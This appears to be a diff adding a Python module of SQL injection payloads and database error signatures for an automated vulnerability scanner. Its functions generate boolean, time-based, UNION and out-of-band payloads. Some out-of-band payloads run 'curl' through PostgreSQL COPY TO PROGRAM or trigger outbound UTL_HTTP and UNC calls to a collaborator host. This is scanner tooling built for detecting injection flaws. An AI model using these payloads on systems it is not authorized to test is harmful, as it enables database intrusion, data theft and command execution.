@@ -1,0 +1,114 @@
+"""SQL injection payloads and error signatures."""
+
+from __future__ import annotations
+
+import re
+
+# Vendor error strings that appear when a stray quote breaks a SQL statement.
+# Deliberately specific to keep false positives near zero.
+SQL_ERROR_SIGNATURES: tuple[re.Pattern[str], ...] = tuple(
+    re.compile(p, re.IGNORECASE)
+    for p in (
+        r"you have an error in your sql syntax",
+        r"warning:\s*mysql",
+        r"mysql_fetch_",
+        r"unclosed quotation mark after the character string",
+        r"quoted string not properly terminated",
+        r"pg_query\(\)|pg_exec\(\)",
+        r"postgresql.{0,20}error",
+        r"psql:.*error",
+        r"ora-\d{5}",
+        r"sqlite3?::|sqlite_error|sqlite3\.operationalerror",
+        r"sqlstate\[",
+        r"odbc sql server driver",
+        r"microsoft ole db provider for sql server",
+        r"native client.*error",
+        r"syntax error at or near",
+    )
+)
+
+# A stray single quote — the classic error-based trigger — and its balanced,
+# harmless counterpart used to confirm the error is quote-driven.
+QUOTE = "'"
+BALANCED_QUOTE = "''"
+
+# Boolean pairs. Each is (true_suffix, false_suffix). We try a string-context pair
+# and a numeric-context pair so verification can reproduce the differential.
+BOOLEAN_PAIRS: tuple[tuple[str, str], ...] = (
+    ("' AND '1'='1", "' AND '1'='2"),
+    (" AND 1=1", " AND 1=2"),
+)
+
+
+def has_sql_error(text: str) -> str | None:
+    for sig in SQL_ERROR_SIGNATURES:
+        m = sig.search(text)
+        if m:
+            return m.group(0)
+    return None
+
+
+# ---------------------------------------------------------------- time-based blind
+# A delay long enough to clear network jitter but not stall the scan. The injection
+# only delays the response when it actually executes, so non-vulnerable inputs stay
+# fast — time-based probing is cheap except on a real hit.
+TIME_DELAY_SECONDS = 4
+
+
+def time_payloads(delay: int) -> tuple[str, ...]:
+    """Per-vendor sleep payloads in string and numeric contexts."""
+    return (
+        f"' AND SLEEP({delay})-- -",              # MySQL, string context
+        f" AND SLEEP({delay})",                     # MySQL, numeric context
+        f"'||(SELECT SLEEP({delay}))||'",           # MySQL, concat context
+        f"'; SELECT pg_sleep({delay})-- -",         # PostgreSQL, stacked
+        f"'; WAITFOR DELAY '0:0:{delay}'-- -",      # MSSQL, stacked
+    )
+
+
+def zero_delay(payload: str, delay: int) -> str:
+    """Turn a time payload into its zero-delay control (proves the delay is ours)."""
+    return payload.replace(f"({delay})", "(0)").replace(f"'0:0:{delay}'", "'0:0:0'")
+
+
+# ----------------------------------------------------------------------- UNION-based
+def union_payloads(marker_a: str, marker_b: str, max_columns: int = 5) -> tuple[str, ...]:
+    """UNION SELECT payloads that SELECT the concatenation of two markers.
+
+    The needle we look for is ``marker_a + marker_b`` — a string that never appears
+    in the payload we send (the two halves are always separated by concat syntax).
+    So the needle can only surface if the database *executed* the UNION and joined
+    them, which cleanly distinguishes real injection from an app that merely reflects
+    (even reflects with the quotes HTML-escaped). Concat syntax is tried per vendor,
+    with the expression placed in every column so any rendered column reveals it."""
+    exprs = (
+        f"CONCAT('{marker_a}','{marker_b}')",  # MySQL
+        f"'{marker_a}'||'{marker_b}'",          # PostgreSQL / Oracle / SQLite
+        f"'{marker_a}'+'{marker_b}'",           # MSSQL
+    )
+    out: list[str] = []
+    for expr in exprs:
+        for n in range(1, max_columns + 1):
+            cols = ",".join([expr] * n)
+            out.append(f"' UNION SELECT {cols}-- -")
+            out.append(f" UNION SELECT {cols}-- -")
+    return tuple(out)
+
+
+# --------------------------------------------------------------- out-of-band (OOB)
+def oob_payloads(url: str, host: str) -> tuple[str, ...]:
+    """Payloads that make the database itself reach out to our collaborator — proof
+    of injection with no in-band signal. Vendor-specific; only DBs that can make the
+    relevant outbound call (Oracle UTL_HTTP, PostgreSQL COPY…PROGRAM, MySQL/MSSQL UNC
+    on Windows) will fire, and only against infrastructure we control."""
+    return (
+        # Oracle — HTTP fetch.
+        f"' || UTL_HTTP.REQUEST('{url}') || '",
+        f"'; SELECT UTL_HTTP.REQUEST('{url}') FROM dual-- -",
+        # PostgreSQL — shell out to curl (needs privileges).
+        f"'; COPY (SELECT '') TO PROGRAM 'curl {url}'-- -",
+        # MySQL — UNC path load triggers an outbound lookup for {host} (Windows).
+        f"' UNION SELECT LOAD_FILE(CONCAT('\\\\\\\\','{host}','\\\\a'))-- -",
+        # MSSQL — UNC directory listing triggers an outbound lookup for {host}.
+        f"'; EXEC master..xp_dirtree '\\\\{host}\\a'-- -",
+    )
